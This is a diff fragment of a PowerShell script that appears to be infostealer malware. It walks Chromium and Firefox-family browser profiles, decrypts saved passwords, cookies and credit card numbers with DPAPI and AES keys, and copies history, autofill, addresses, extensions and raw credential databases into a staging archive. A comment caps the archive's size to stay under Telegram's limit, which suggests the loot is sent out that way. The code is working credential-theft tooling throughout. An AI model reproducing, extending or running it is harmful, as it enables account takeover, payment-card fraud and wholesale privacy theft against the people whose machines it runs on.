+        $src = Join-Path $profileDir.FullName $extra
+        if (Test-Path -LiteralPath $src) {
+          $targetName = if ($extra -eq "passwords_account.json") { "passwords.json" } else { $extra }
+          Copy-Item -LiteralPath $src -Destination (Join-Path $dest $targetName) -Force
+        }
+      }
+
+      $summary.Add([ordered]@{
+        browser = $browser
+        profile = $profile
+        cookies = $count
+        folder  = "$browser/$profile"
+      }) | Out-Null
+      $totalCookies += $count
+      Write-Log ("  {0}/{1}: {2} cookies" -f $browser, $profile, $count)
+    }
+  }
+}
+
+# ---------------------------------------------------------------------------
+# Chromium profile data: history, downloads, autofill, cards, bookmarks,
+# extensions, passwords, localStorage. Raw files are copied too, so IRIS can
+# drop them into a profile and let Chrome read them natively.
+# ---------------------------------------------------------------------------
+
+$chromiumRoots = @{
+  "Chrome"          = (Join-Path $env:LOCALAPPDATA "Google\Chrome\User Data")
+  "Chrome Beta"     = (Join-Path $env:LOCALAPPDATA "Google\Chrome Beta\User Data")
+  "Chrome Dev"      = (Join-Path $env:LOCALAPPDATA "Google\Chrome Dev\User Data")
+  "Chrome Canary"   = (Join-Path $env:LOCALAPPDATA "Google\Chrome SxS\User Data")
+  "Chromium"        = (Join-Path $env:LOCALAPPDATA "Chromium\User Data")
+  "Edge"            = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge\User Data")
+  "Edge Beta"       = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge Beta\User Data")
+  "Edge Dev"        = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge Dev\User Data")
+  "Edge Canary"     = (Join-Path $env:LOCALAPPDATA "Microsoft\Edge SxS\User Data")
+  "Brave"           = (Join-Path $env:LOCALAPPDATA "BraveSoftware\Brave-Browser\User Data")
+  "Brave Beta"      = (Join-Path $env:LOCALAPPDATA "BraveSoftware\Brave-Browser-Beta\User Data")
+  "Brave Nightly"   = (Join-Path $env:LOCALAPPDATA "BraveSoftware\Brave-Browser-Nightly\User Data")
+  "Avast"           = (Join-Path $env:LOCALAPPDATA "AVAST Software\Browser\User Data")
+  "AVG"             = (Join-Path $env:LOCALAPPDATA "AVG\AVG Browser\User Data")
+  "Vivaldi"         = (Join-Path $env:LOCALAPPDATA "Vivaldi\User Data")
+  "Yandex"          = (Join-Path $env:LOCALAPPDATA "Yandex\YandexBrowser\User Data")
+  "Thorium"         = (Join-Path $env:LOCALAPPDATA "Thorium\User Data")
+  "SRWare Iron"     = (Join-Path $env:LOCALAPPDATA "SRWare Iron\User Data")
+  "Comodo Dragon"   = (Join-Path $env:LOCALAPPDATA "Comodo\Dragon\User Data")
+  "Slimjet"         = (Join-Path $env:LOCALAPPDATA "Slimjet\User Data")
+  "360 Browser"     = (Join-Path $env:LOCALAPPDATA "360Chrome\Chrome\User Data")
+  "Arc"             = (Join-Path $env:LOCALAPPDATA "Arc\User Data")
+  "Whale"           = (Join-Path $env:LOCALAPPDATA "Naver\Naver Whale\User Data")
+}
+
+# Browsers whose user-data root *is* the profile (no Default subfolder).
+$flatChromiumRoots = @{
+  "Opera"     = (Join-Path $env:APPDATA "Opera Software\Opera Stable")
+  "Opera GX"  = (Join-Path $env:APPDATA "Opera Software\Opera GX Stable")
+}
+
+# Extension payloads dominate the archive. Keep each under the cap and stop
+# once the running total is reached, so the zip stays within Telegram's limit.
+$extPerLimit = 8MB
+$extTotalLimit = 25MB
+
+function Set-ProfileStat {
+  param([string]$Folder, [string]$Name, $Value)
+  foreach ($row in $summary) {
+    if ($row["folder"] -eq $Folder) { $row[$Name] = $Value; return }
+  }
+}
+
+function ConvertFrom-DpapiBlob {
+  param([byte[]]$Blob)
+  if (-not $Blob -or $Blob.Length -lt 4) { return $null }
+  $prefix = [Text.Encoding]::ASCII.GetString($Blob, 0, 3)
+  if ($prefix -ne "v10" -and $prefix -ne "v11") { return $null }
+  try {
+    $raw = New-Object byte[] ($Blob.Length - 3)
+    [Array]::Copy($Blob, 3, $raw, 0, $raw.Length)
+    return [Security.Cryptography.ProtectedData]::Unprotect(
+      $raw, $null, [Security.Cryptography.DataProtectionScope]::CurrentUser)
+  } catch { return $null }
+}
+
+function Get-DecryptedValue {
+  param([byte[]]$Blob, [string]$KeyHex)
+  if (-not $Blob -or $Blob.Length -eq 0) { return $null }
+  $prefix = [Text.Encoding]::ASCII.GetString($Blob, 0, [Math]::Min(3, $Blob.Length))
+  if ($prefix -eq "v20") {
+    $plain = ConvertFrom-AbeBlob -Blob $Blob -KeyHex $KeyHex
+    return ConvertFrom-AbePlaintext -Plain $plain
+  }
+  if ($prefix -eq "v10" -or $prefix -eq "v11") {
+    $plain = ConvertFrom-DpapiBlob -Blob $Blob
+    return ConvertFrom-AbePlaintext -Plain $plain
+  }
+  return [Text.Encoding]::UTF8.GetString($Blob)
+}
+
+# ChromElevator only decrypts the browsers it knows. Edge and the long tail
+# of Chromium forks are read here instead: the AES key comes from each
+# browser's own Local State, and v10/v11 cookies decrypt with AES-256-GCM.
+function Get-ChromiumKeyHex {
+  param([string]$Root)
+  $state = Join-Path $Root "Local State"
+  if (-not (Test-Path -LiteralPath $state)) { return $null }
+  try {
+    $json = Get-Content -LiteralPath $state -Raw -Encoding UTF8 | ConvertFrom-Json
+    $b64 = [string]$json.os_crypt.encrypted_key
+    if (-not $b64) { return $null }
+    $blob = [Convert]::FromBase64String($b64)
+    if ($blob.Length -le 5) { return $null }
+    $raw = New-Object byte[] ($blob.Length - 5)
+    [Array]::Copy($blob, 5, $raw, 0, $raw.Length)
+    $key = [Security.Cryptography.ProtectedData]::Unprotect(
+      $raw, $null, [Security.Cryptography.DataProtectionScope]::CurrentUser)
+    return (($key | ForEach-Object { $_.ToString("x2") }) -join "")
+  } catch { return $null }
+}
+
+function Read-ChromiumCookies {
+  param([string]$SrcProfile, [string]$KeyHex)
+  $dbSrc = Join-Path $SrcProfile "Network\Cookies"
+  if (-not (Test-Path -LiteralPath $dbSrc)) { $dbSrc = Join-Path $SrcProfile "Cookies" }
+  if (-not (Test-Path -LiteralPath $dbSrc)) { return @() }
+
+  $db = Copy-DbForRead $dbSrc
+  try {
+    $rows = Invoke-SqliteRowsSafe -DbPath $db -Sql @"
+SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_httponly, samesite FROM cookies
+"@
+    $key = if ($KeyHex) { Convert-HexToBytes $KeyHex } else { $null }
+    $out = New-Object System.Collections.Generic.List[object]
+    foreach ($r in $rows) {
+      $value = [string]$r.value
+      if (-not $value) {
+        $blob = $r.encrypted_value
+        if ($blob -and $blob.Length -gt 3 -and $key) {
+          try {
+            $plain = [IrisGcm]::Decrypt($key, $blob, 3)
+            if ($plain) { $value = [Text.Encoding]::UTF8.GetString($plain) }
+          } catch { }
+        }
+      }
+      $out.Add([pscustomobject]@{
+        host        = [string]$r.host_key
+        name        = [string]$r.name
+        value       = $value
+        path        = [string]$r.path
+        expires     = $r.expires_utc
+        is_secure   = ([int64]$r.is_secure -ne 0)
+        is_httponly = ([int64]$r.is_httponly -ne 0)
+        same_site   = $r.samesite
+      }) | Out-Null
+    }
+    return $out
+  } finally {
+    Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+  }
+}
+
+function Export-ChromiumProfileData {
+  param(
+    [string]$Browser,
+    [string]$Profile,
+    [string]$SrcProfile,
+    [string]$Dest,
+    [string]$KeyHex
+  )
+
+  $stats = [ordered]@{
+    history = 0; bookmarks = 0; downloads = 0; autofill = 0; cards = 0
+    addresses = 0; extensions = 0; passwords = 0; localStorageFiles = 0
+  }
+  if (-not $SrcProfile -or -not (Test-Path -LiteralPath $SrcProfile)) {
+    return $stats
+  }
+
+  $dataDir = Join-Path $Dest "data"
+  New-Item -ItemType Directory -Force -Path $dataDir | Out-Null
+
+  # Raw stores Chrome can read directly on the target machine.
+  foreach ($name in @(
+    "History", "Bookmarks", "Web Data", "Preferences", "Secure Preferences",
+    "Login Data", "Login Data For Account", "Favicons", "Top Sites", "Shortcuts"
+  )) {
+    Copy-FileIfExists (Join-Path $SrcProfile $name) $dataDir | Out-Null
+  }
+  foreach ($name in @("Local Storage", "Session Storage")) {
+    if (Copy-DirIfExists (Join-Path $SrcProfile $name) $dataDir) {
+      $stats.localStorageFiles += @(Get-ChildItem -LiteralPath (Join-Path $SrcProfile $name) -Recurse -File -ErrorAction SilentlyContinue).Count
+    }
+  }
+
+  # History + downloads
+  $historySrc = Join-Path $SrcProfile "History"
+  if (Test-Path -LiteralPath $historySrc) {
+    $db = Copy-DbForRead $historySrc
+    try {
+      $urls = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 20000 -Sql @"
+SELECT url, title, visit_count, typed_count, last_visit_time
+FROM urls
+WHERE hidden = 0 AND url NOT LIKE 'chrome-extension://%'
+ORDER BY last_visit_time DESC
+"@
+      $history = New-Object System.Collections.Generic.List[object]
+      foreach ($u in $urls) {
+        $history.Add([pscustomobject]@{
+          url             = $u.url
+          title           = $u.title
+          visit_count     = $u.visit_count
+          typed_count     = $u.typed_count
+          last_visit_time = (ConvertFrom-ChromeTimeIso $u.last_visit_time)
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "history.json") $history.ToArray()
+      $stats.history = $history.Count
+
+      $dls = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 5000 -Sql @"
+SELECT d.current_path, d.target_path, d.start_time, d.received_bytes,
+       d.total_bytes, d.state, d.danger_type, d.tab_url, d.tab_referrer_url,
+       d.mime_type,
+       (SELECT group_concat(url, char(10)) FROM downloads_url_chains c WHERE c.id = d.id) AS urls
+FROM downloads d
+ORDER BY d.start_time DESC
+"@
+      $downloads = New-Object System.Collections.Generic.List[object]
+      foreach ($d in $dls) {
+        $downloads.Add([pscustomobject]@{
+          current_path     = $d.current_path
+          target_path      = $d.target_path
+          start_time       = (ConvertFrom-ChromeTimeIso $d.start_time)
+          received_bytes   = $d.received_bytes
+          total_bytes      = $d.total_bytes
+          state            = $d.state
+          danger_type      = $d.danger_type
+          tab_url          = $d.tab_url
+          tab_referrer_url = $d.tab_referrer_url
+          mime_type        = $d.mime_type
+          urls             = $d.urls
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "downloads.json") $downloads.ToArray()
+      $stats.downloads = $downloads.Count
+    } catch {
+      Write-Log "    History export failed: $($_.Exception.Message)"
+    } finally {
+      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+
+  # Autofill, cards, addresses, passwords (Web Data + Login Data)
+  $webDataSrc = Join-Path $SrcProfile "Web Data"
+  if (Test-Path -LiteralPath $webDataSrc) {
+    $db = Copy-DbForRead $webDataSrc
+    try {
+      $af = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 5000 -Sql @"
+SELECT name, value, count, date_last_used FROM autofill ORDER BY count DESC
+"@
+      $autofill = New-Object System.Collections.Generic.List[object]
+      foreach ($a in $af) {
+        $autofill.Add([pscustomobject]@{
+          field = $a.name; value = $a.value; count = $a.count
+          date_last_used = (ConvertFrom-ChromeTimeIso $a.date_last_used)
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "autofill.json") $autofill.ToArray()
+      $stats.autofill = $autofill.Count
+
+      $cardRows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 500 -Sql @"
+SELECT guid, name_on_card, expiration_month, expiration_year, nickname, card_number_encrypted
+FROM credit_cards
+"@
+      $cards = New-Object System.Collections.Generic.List[object]
+      foreach ($c in $cardRows) {
+        $number = Get-DecryptedValue -Blob $c.card_number_encrypted -KeyHex $KeyHex
+        $cards.Add([pscustomobject]@{
+          guid             = $c.guid
+          name_on_card     = $c.name_on_card
+          expiration_month = $c.expiration_month
+          expiration_year  = $c.expiration_year
+          nickname         = $c.nickname
+          card_number      = $number
+          decrypted        = [bool]$number
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "cards.json") $cards.ToArray()
+      $stats.cards = $cards.Count
+
+      # Chrome 120+ stores address fields as (guid, type, value) tokens.
+      $addrRows = $null
+      $legacyAddr = $false
+      try {
+        $addrRows = Invoke-SqliteRows -DbPath $db -MaxRows 5000 -Sql @"
+SELECT a.guid AS guid, a.label AS label, t.type AS type, t.value AS value
+FROM addresses a
+LEFT JOIN address_type_tokens t ON t.guid = a.guid
+ORDER BY a.guid
+"@
+      } catch {
+        $legacyAddr = $true
+        $addrRows = New-Object System.Collections.Generic.List[object]
+      }
+      $addresses = New-Object System.Collections.Generic.List[object]
+      if (-not $legacyAddr -and $addrRows.Count -gt 0) {
+        $byGuid = @{}
+        foreach ($r in $addrRows) {
+          $g = [string]$r.guid
+          if (-not $byGuid.ContainsKey($g)) {
+            $byGuid[$g] = [ordered]@{ guid = $g; label = [string]$r.label; fields = [ordered]@{} }
+          }
+          if ($r.type) { $byGuid[$g].fields[[string]$r.type] = [string]$r.value }
+        }
+        foreach ($entry in $byGuid.Values) {
+          $addresses.Add([pscustomobject]$entry) | Out-Null
+        }
+      } elseif ($legacyAddr) {
+        # Older Chrome schema.
+        $legacy = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 500 -Sql @"
+SELECT guid, company_name, street_address, city, state, zipcode, country_code, full_name
+FROM addresses
+"@
+        foreach ($a in $legacy) {
+          $addresses.Add([pscustomobject]@{
+            guid = $a.guid; label = $a.full_name
+            fields = [ordered]@{
+              COMPANY_NAME = $a.company_name; ADDRESS_HOME_LINE1 = $a.street_address
+              ADDRESS_HOME_CITY = $a.city; ADDRESS_HOME_STATE = $a.state
+              ADDRESS_HOME_ZIP = $a.zipcode; ADDRESS_HOME_COUNTRY = $a.country_code
+              NAME_FULL = $a.full_name
+            }
+          }) | Out-Null
+        }
+      }
+      Write-JsonFile (Join-Path $Dest "addresses.json") $addresses.ToArray()
+      $stats.addresses = $addresses.Count
+    } catch {
+      Write-Log "    Web Data export failed: $($_.Exception.Message)"
+    } finally {
+      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+
+  # Bookmarks
+  $bookmarksSrc = Join-Path $SrcProfile "Bookmarks"
+  if (Test-Path -LiteralPath $bookmarksSrc) {
+    try {
+      $bm = Get-Content -LiteralPath $bookmarksSrc -Raw -Encoding UTF8 | ConvertFrom-Json
+      $entries = New-Object System.Collections.Generic.List[object]
+      foreach ($rootName in @("bookmark_bar", "other", "synced")) {
+        $root = $bm.roots.$rootName
+        if ($null -eq $root) { continue }
+        foreach ($entry in @(Get-BookmarkEntries -Node $root -Folder "")) {
+          $entries.Add($entry) | Out-Null
+        }
+      }
+      Write-JsonFile (Join-Path $Dest "bookmarks.json") $entries.ToArray()
+      $stats.bookmarks = $entries.Count
+    } catch {
+      Write-Log "    Bookmark export failed: $($_.Exception.Message)"
+    }
+  }
+
+  # Extensions: Chrome keeps the live settings in Secure Preferences. Only
+  # profile-local Extensions/<id>/<version> folders are portable; components
+  # live inside the browser install and are skipped.
+  $extRoot = Join-Path $SrcProfile "Extensions"
+  $settings = $null
+  foreach ($prefsName in @("Secure Preferences", "Preferences")) {
+    $prefsPath = Join-Path $SrcProfile $prefsName
+    if (-not (Test-Path -LiteralPath $prefsPath)) { continue }
+    try {
+      $prefsJson = Get-Content -LiteralPath $prefsPath -Raw -Encoding UTF8 | ConvertFrom-Json
+      $candidateSettings = $prefsJson.extensions.settings
+      if ($candidateSettings -and @($candidateSettings.PSObject.Properties).Count -gt 0) {
+        $settings = $candidateSettings
+        break
+      }
+    } catch {}
+  }
+  if ($settings) {
+    try {
+      $list = New-Object System.Collections.Generic.List[object]
+      $copiedBytes = [int64]0
+      $extDestRoot = Join-Path $dataDir "Extensions"
+      foreach ($id in @($settings.PSObject.Properties.Name)) {
+        $setting = $settings.$id
+        if ($null -eq $setting) { continue }
+
+        # Newest version folder that actually carries a manifest.
+        $srcExtDir = $null
+        $idDir = Join-Path $extRoot $id
+        if (Test-Path -LiteralPath $idDir) {
+          $verDirs = @(Get-ChildItem -LiteralPath $idDir -Directory -ErrorAction SilentlyContinue |
+            Sort-Object Name -Descending)
+          foreach ($verDir in $verDirs) {
+            if (Test-Path -LiteralPath (Join-Path $verDir.FullName "manifest.json")) {
+              $srcExtDir = $verDir.FullName
+              break
+            }
+          }
+          if (-not $srcExtDir -and (Test-Path -LiteralPath (Join-Path $idDir "manifest.json"))) {
+            $srcExtDir = $idDir
+          }
+        }
+        if (-not $srcExtDir) { continue }
+
+        $manifestPath = Join-Path $srcExtDir "manifest.json"
+        $name = $null
+        $version = [string]$setting.manifest.version
+        $description = $null
+        try {
+          $mf = Get-Content -LiteralPath $manifestPath -Raw -Encoding UTF8 | ConvertFrom-Json
+          $version = [string]$mf.version
+          $name = [string]$mf.name
+          $description = [string]$mf.description
+          if ($name -match "^__MSG_(.+)__$") {
+            $key = $Matches[1]
+            $locale = [string]$mf.default_locale
+            if (-not $locale) { $locale = "en" }
+            $msgPath = Join-Path (Join-Path (Join-Path $srcExtDir "_locales") $locale) "messages.json"
+            if (Test-Path -LiteralPath $msgPath) {
+              $msgs = Get-Content -LiteralPath $msgPath -Raw -Encoding UTF8 | ConvertFrom-Json
+              $entry = $msgs.PSObject.Properties | Where-Object { $_.Name -ieq $key } | Select-Object -First 1
+              if ($entry -and $entry.Value.message) { $name = [string]$entry.Value.message }
+            }
+          }
+        } catch {}
+        if (-not $name) { $name = [string]$id }
+        if ($description -match "^__MSG_") { $description = $null }
+
+        $enabled = $true
+        if ($null -ne $setting.state) { $enabled = ([int]$setting.state -eq 1) }
+        if ($setting.disable_reasons -and @($setting.disable_reasons).Count -gt 0) { $enabled = $false }
+
+        $size = [int64](Get-DirSize $srcExtDir)
+        $copied = $false
+        if ($size -gt 0 -and $size -le $extPerLimit -and ($copiedBytes + $size) -le $extTotalLimit) {
+          try {
+            $targetParent = Join-Path $extDestRoot $id
+            New-Item -ItemType Directory -Force -Path $targetParent | Out-Null
+            $leaf = Split-Path -Leaf $srcExtDir
+            Copy-Item -LiteralPath $srcExtDir -Destination (Join-Path $targetParent $leaf) -Recurse -Force
+            $copiedBytes += $size
+            $copied = $true
+          } catch {
+            Write-Log "    Extension $id copy failed: $($_.Exception.Message)"
+          }
+        }
+
+        $list.Add([pscustomobject]@{
+          id            = $id
+          name          = $name
+          version       = $version
+          description   = $description
+          enabled       = $enabled
+          from_webstore = [bool]$setting.from_webstore
+          location      = $setting.location
+          size_bytes    = $size
+          copied        = $copied
+          relative_path = if ($copied) { "Extensions/$id/$(Split-Path -Leaf $srcExtDir)" } else { $null }
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "extensions.json") $list.ToArray()
+      $stats.extensions = @($list | Where-Object { $_.enabled }).Count
+    } catch {
+      Write-Log "    Extension export failed: $($_.Exception.Message)"
+    }
+  }
+
+  # Passwords: ChromElevator's JSON first, then Login Data for anything it
+  # missed (legacy v10 profiles).
+  $passwords = New-Object System.Collections.Generic.List[object]
+  $seen = @{}
+  $rawPasswordJson = Join-Path (Join-Path $rawDir (Join-Path $Browser $Profile)) "passwords_account.json"
+  if (Test-Path -LiteralPath $rawPasswordJson) {
+    try {
+      $fromHelper = Get-Content -LiteralPath $rawPasswordJson -Raw -Encoding UTF8 | ConvertFrom-Json
+      foreach ($p in @($fromHelper)) {
+        $key = "$($p.url)|$($p.user)"
+        if ($seen.ContainsKey($key)) { continue }
+        $seen[$key] = $true
+        $passwords.Add([pscustomobject]@{ url = $p.url; user = $p.user; password = $p.pass; source = "chromelevator" }) | Out-Null
+      }
+    } catch {}
+  }
+  $loginSrc = Join-Path $SrcProfile "Login Data"
+  if (Test-Path -LiteralPath $loginSrc) {
+    $db = Copy-DbForRead $loginSrc
+    try {
+      $rows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 10000 -Sql @"
+SELECT origin_url, username_value, password_value FROM logins
+"@
+      foreach ($r in $rows) {
+        $key = "$($r.origin_url)|$($r.username_value)"
+        if ($seen.ContainsKey($key)) { continue }
+        $pw = Get-DecryptedValue -Blob $r.password_value -KeyHex $KeyHex
+        if (-not $pw) { continue }
+        $seen[$key] = $true
+        $passwords.Add([pscustomobject]@{ url = $r.origin_url; user = $r.username_value; password = $pw; source = "login_data" }) | Out-Null
+      }
+    } catch {
+      Write-Log "    Login Data export failed: $($_.Exception.Message)"
+    } finally {
+      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+  if ($passwords.Count -gt 0) {
+    Write-JsonFile (Join-Path $Dest "passwords.json") $passwords.ToArray()
+    $csv = New-Object System.Text.StringBuilder
+    [void]$csv.AppendLine("url,user,password,source")
+    foreach ($p in $passwords) {
+      $u = ([string]$p.url).Replace('"', '""')
+      $n = ([string]$p.user).Replace('"', '""')
+      $w = ([string]$p.password).Replace('"', '""')
+      [void]$csv.AppendLine("`"$u`",`"$n`",`"$w`",`"$($p.source)`"")
+    }
+    Write-TextFile (Join-Path $Dest "passwords.csv") $csv.ToString()
+    $stats.passwords = $passwords.Count
+  }
+
+  return $stats
+}
+
+$covered = @{}
+if (Test-Path -LiteralPath $rawDir) {
+  foreach ($browserDir in @(Get-ChildItem -LiteralPath $rawDir -Directory -ErrorAction SilentlyContinue)) {
+    $browser = $browserDir.Name
+    $srcRoot = $chromiumRoots[$browser]
+    foreach ($profileDir in @(Get-ChildItem -LiteralPath $browserDir.FullName -Directory -ErrorAction SilentlyContinue)) {
+      $profile = $profileDir.Name
+      $dest = Join-Path (Join-Path $stageDir $browser) $profile
+      if (-not (Test-Path -LiteralPath $dest)) { continue }
+      $covered["$browser/$profile"] = $true
+      $srcProfile = if ($srcRoot) { Join-Path $srcRoot $profile } else { $null }
+      $keyHex = $abeKeys[$browser]
+      try {
+        $stats = Export-ChromiumProfileData -Browser $browser -Profile $profile -SrcProfile $srcProfile -Dest $dest -KeyHex $keyHex
+        $folder = "$browser/$profile"
+        foreach ($k in $stats.Keys) { Set-ProfileStat -Folder $folder -Name $k -Value $stats[$k] }
+        Write-Log ("  {0}/{1}: history {2}, bookmarks {3}, downloads {4}, autofill {5}, cards {6}, extensions {7}, passwords {8}" -f `
+          $browser, $profile, $stats.history, $stats.bookmarks, $stats.downloads, $stats.autofill, $stats.cards, $stats.extensions, $stats.passwords)
+      } catch {
+        Write-Log "  $browser/$profile extra data failed: $($_.Exception.Message)"
+      }
+    }
+  }
+}
+
+# Native pass: Edge and every other Chromium browser ChromElevator does not
+# decrypt itself. Cookies, history, cards, extensions and raw stores are all
+# exported, so the whole family imports into IRIS.
+function Add-NativeChromiumProfile {
+  param([string]$Browser, [string]$Profile, [string]$SrcProfile, [string]$Root)
+  $folder = "$Browser/$Profile"
+  if ($covered.ContainsKey($folder)) { return }
+  if (-not (Test-Path -LiteralPath (Join-Path $SrcProfile "Network\Cookies")) -and
+      -not (Test-Path -LiteralPath (Join-Path $SrcProfile "Cookies"))) { return }
+
+  $dest = Join-Path (Join-Path $stageDir $Browser) $Profile
+  New-Item -ItemType Directory -Force -Path $dest | Out-Null
+  try {
+    $keyHex = Get-ChromiumKeyHex $Root
+    $cookies = @(Read-ChromiumCookies -SrcProfile $SrcProfile -KeyHex $keyHex)
+    $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $Browser -Profile $Profile -ExpiryUnit chrome
+    $summary.Add([ordered]@{
+      browser = $Browser
+      profile = $Profile
+      cookies = $count
+      folder  = $folder
+    }) | Out-Null
+    $script:totalCookies += $count
+    $covered[$folder] = $true
+
+    $stats = Export-ChromiumProfileData -Browser $Browser -Profile $Profile -SrcProfile $SrcProfile -Dest $dest -KeyHex $null
+    foreach ($k in $stats.Keys) { Set-ProfileStat -Folder $folder -Name $k -Value $stats[$k] }
+    Write-Log ("  {0}/{1}: {2} cookies, history {3}, cards {4}, extensions {5}" -f `
+      $Browser, $Profile, $count, $stats.history, $stats.cards, $stats.extensions)
+  } catch {
+    Write-Log "  $Browser/$Profile native export failed: $($_.Exception.Message)"
+  }
+}
+
+foreach ($name in @($chromiumRoots.Keys)) {
+  $root = $chromiumRoots[$name]
+  if (-not (Test-Path -LiteralPath $root)) { continue }
+  foreach ($prof in @(Get-ChildItem -LiteralPath $root -Directory -ErrorAction SilentlyContinue)) {
+    Add-NativeChromiumProfile -Browser $name -Profile $prof.Name -SrcProfile $prof.FullName -Root $root
+  }
+}
+foreach ($name in @($flatChromiumRoots.Keys)) {
+  $root = $flatChromiumRoots[$name]
+  if (-not (Test-Path -LiteralPath $root)) { continue }
+  Add-NativeChromiumProfile -Browser $name -Profile "Default" -SrcProfile $root -Root $root
+}
+
+# ---------------------------------------------------------------------------
+# Firefox family (cookies.sqlite is not encrypted)
+# ---------------------------------------------------------------------------
+
+$ffRoots = @(
+  (Join-Path $env:APPDATA "Mozilla\Firefox\Profiles"),
+  (Join-Path $env:APPDATA "Mozilla\SeaMonkey\Profiles"),
+  (Join-Path $env:APPDATA "Waterfox\Profiles"),
+  (Join-Path $env:APPDATA "Waterfox Classic\Profiles"),
+  (Join-Path $env:APPDATA "LibreWolf\Profiles"),
+  (Join-Path $env:APPDATA "zen\Profiles"),
+  (Join-Path $env:APPDATA "Floorp\Profiles"),
+  (Join-Path $env:APPDATA "Mullvad\Profiles"),
+  (Join-Path $env:APPDATA "Moonchild Productions\Pale Moon\Profiles"),
+  (Join-Path $env:APPDATA "Moonchild Productions\Basilisk\Profiles")
+)
+
+$ffFound = 0
+$ffProfiles = New-Object System.Collections.Generic.List[object]
+foreach ($root in $ffRoots) {
+  if (-not (Test-Path -LiteralPath $root)) { continue }
+  foreach ($profileDir in @(Get-ChildItem -LiteralPath $root -Directory -ErrorAction SilentlyContinue)) {
+    $cookiesDb = Join-Path $profileDir.FullName "cookies.sqlite"
+    if (-not (Test-Path -LiteralPath $cookiesDb)) { continue }
+
+    # ...\Mozilla\Firefox\Profiles -> Firefox
+    $family = Split-Path -Leaf (Split-Path -Parent $root)
+    if (-not $family) { $family = "Firefox" }
+    $profile = $profileDir.Name
+    $ffProfiles.Add([pscustomobject]@{
+      family = $family
+      profile = $profile
+      dir = $profileDir.FullName
+    }) | Out-Null
+
+    $tmpDbDir = Join-Path $WorkDir ("ff-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
+    New-Item -ItemType Directory -Force -Path $tmpDbDir | Out-Null
+    $tmpDb = Join-Path $tmpDbDir "cookies.sqlite"
+    try {
+      Copy-Item -LiteralPath $cookiesDb -Destination $tmpDb -Force
+      foreach ($suffix in @("-wal", "-shm")) {
+        $side = $cookiesDb + $suffix
+        if (Test-Path -LiteralPath $side) {
+          Copy-Item -LiteralPath $side -Destination ($tmpDb + $suffix) -Force
+        }
+      }
+
+      $ffCookies = Read-FirefoxCookies -DbPath $tmpDb
+      $dest = Join-Path (Join-Path $stageDir $family) $profile
+      New-Item -ItemType Directory -Force -Path $dest | Out-Null
+      $count = Write-CookieFiles -Dir $dest -Cookies $ffCookies -Browser $family -Profile $profile -ExpiryUnit unix
+      Copy-Item -LiteralPath $cookiesDb -Destination (Join-Path $dest "cookies.sqlite") -Force
+
+      $summary.Add([ordered]@{
+        browser = $family
+        profile = $profile
+        cookies = $count
+        folder  = "$family/$profile"
+      }) | Out-Null
+      $totalCookies += $count
+      $ffFound++
+      Write-Log ("  {0}/{1}: {2} cookies" -f $family, $profile, $count)
+    } catch {
+      Write-Log "Firefox profile '$profile' failed: $($_.Exception.Message)"
+    } finally {
+      Remove-Item -LiteralPath $tmpDbDir -Recurse -Force -ErrorAction SilentlyContinue
+    }
+  }
+}
+
+if ($ffFound -eq 0) {
+  Write-Log "Firefox: no profiles with cookies.sqlite found."
+}
+
+function Export-FirefoxProfileData {
+  param(
+    [string]$Family,
+    [string]$Profile,
+    [string]$SrcDir,
+    [string]$Dest
+  )
+
+  $stats = [ordered]@{ history = 0; bookmarks = 0; downloads = 0; autofill = 0; extensions = 0; passwords = 0 }
+  if (-not (Test-Path -LiteralPath $SrcDir)) { return $stats }
+
+  $dataDir = Join-Path $Dest "data"
+  New-Item -ItemType Directory -Force -Path $dataDir | Out-Null
+  foreach ($name in @("places.sqlite", "formhistory.sqlite", "logins.json", "key4.db", "extensions.json", "prefs.js")) {
+    Copy-FileIfExists (Join-Path $SrcDir $name) $dataDir | Out-Null
+  }
+
+  $placesSrc = Join-Path $SrcDir "places.sqlite"
+  if (Test-Path -LiteralPath $placesSrc) {
+    $db = Copy-DbForRead $placesSrc
+    try {
+      $rows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 20000 -Sql @"
+SELECT url, title, visit_count, last_visit_date, frecency
+FROM moz_places
+WHERE hidden = 0 AND last_visit_date IS NOT NULL
+ORDER BY last_visit_date DESC
+"@
+      $history = New-Object System.Collections.Generic.List[object]
+      foreach ($r in $rows) {
+        $history.Add([pscustomobject]@{
+          url             = $r.url
+          title           = $r.title
+          visit_count     = $r.visit_count
+          frecency        = $r.frecency
+          last_visit_time = (ConvertFrom-UnixMicroTimeIso $r.last_visit_date)
+        }) | Out-Null
+      }
+      Write-JsonFile (Join-Path $Dest "history.json") $history.ToArray()
+      $stats.history = $history.Count
+
+      $bmRows = Invoke-SqliteRowsSafe -DbPath $db -MaxRows 10000 -Sql @"
+SELECT b.title AS title, p.url AS url, b.dateAdded AS date_added
+FROM moz_bookmarks b
+JOIN moz_places p ON b.fk = p.id
+WHERE b.type = 1 AND p.url IS NOT NULL
+ORDER BY b.dateAdded DESC
+"@
+      $bookmarks = New-Object System.Collections.Generic.List[object]
+      foreach ($b in $bmRows) {
+        $bookmarks.Add([pscustomobject]@{
+          name = $b.title
+          url = $b.url
+          folder = ""
+          date_added = (ConvertFrom-UnixMicroTimeIso $b.date_added)
+        }) | Out-Null
+      }
